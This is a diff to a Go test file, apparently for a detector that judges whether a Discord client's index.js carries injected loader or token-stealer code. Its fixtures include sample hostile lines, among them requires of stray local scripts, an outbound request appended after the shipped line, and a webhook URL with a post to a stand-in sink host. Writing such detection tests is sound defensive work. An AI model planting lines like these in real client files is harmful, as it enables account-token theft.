@@ -66,7 +66,7 @@ module.exports = require('./core.asar');
 		{"loader, forward slashes", `require("C:/Users/Public/x.js");` + "\n" + shipped, Loader, "", 1, 0},
 		{"loader with a \\u escape", `require("C:\\x\u0041.js");` + "\n" + shipped, Injected, "", 0, 0},
 		{"loader hiding its name", `require("C:\\\x41.js");` + "\n" + shipped, Injected, "", 0, 0},
-		{"stealer code", stealer, Injected, "", 0, 2},
+		{"stealer code", stealer, Injected, "", 0, 1},
 		{"code after the line", shipped + "require('https').get('https://example.invalid/x');\n", Injected, "", 0, 1},
 		{"line twice", shipped + shipped, Injected, "", 0, 0},
 		{"line missing", "require('C:\\\\x.js');\n", Injected, "", 0, 0},
@@ -85,6 +85,18 @@ module.exports = require('./core.asar');
 				t.Fatalf("Judge = %+v, want kind %s mod %q loads %d links %d", j, c.want, c.mod, c.loads, c.links)
 			}
 		})
+	}
+}
+
+func TestJudgeLinksLeaveOutDiscordsOwn(t *testing.T) {
+	j := Judge([]byte(`const f = {urls: ['https://discord.com/api/v*/auth/login', 'https://canary.discord.com/api/v9/users/@me', 'wss://gateway.discord.gg']};
+const hook = "https://discord.com/api/webhooks/123/abc"; post("https://sink.example.invalid/x");
+module.exports = require('./core.asar');`))
+	if j.Kind != Injected || len(j.Links) != 2 || j.Links[0] != "https://discord.com/api/webhooks/123/abc" || j.Links[1] != "https://sink.example.invalid/x" {
+		t.Errorf("%+v", j)
+	}
+	if discordOwn("https://discord.com.evil.example/x") {
+		t.Error("a look-alike host taken for Discord's own")
 	}
 }
 
